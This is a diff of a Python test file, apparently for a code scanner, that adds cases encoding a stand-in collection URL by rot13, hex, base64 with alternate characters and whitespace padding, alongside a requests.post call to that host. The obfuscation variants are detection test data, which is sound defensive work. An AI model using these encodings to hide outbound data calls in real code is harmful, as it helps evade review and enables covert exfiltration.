@@ -652,6 +652,12 @@ HIDDEN = "http://collect.example/x"
         f"requests.post(bytes.fromhex('{HIDDEN.encode().hex()}').decode())",
         f"codecs.decode('{codecs.encode(HIDDEN, 'rot13')}', 'rot13')",
         f"zlib.decompress({zlib.compress(HIDDEN.encode())!r})",
+        f"codecs.decode('{codecs.encode(HIDDEN, 'rot13')}', 'rot-13')",
+        f"codecs.decode('{codecs.encode(HIDDEN, 'rot13')}', 'ROT13')",
+        f"codecs.decode('{HIDDEN.encode().hex()}', 'hex_codec')",
+        f"codecs.decode(encoding='hex', obj='{HIDDEN.encode().hex()}')",
+        f"base64.b64decode(altchars=b'-_', s='{encoded(HIDDEN)}')",
+        f"base64.b64decode('{encoded(HIDDEN)}{' ' * 2000}')",
     ],
 )
 def test_an_address_hidden_in_a_constant_is_medium(call: str) -> None:
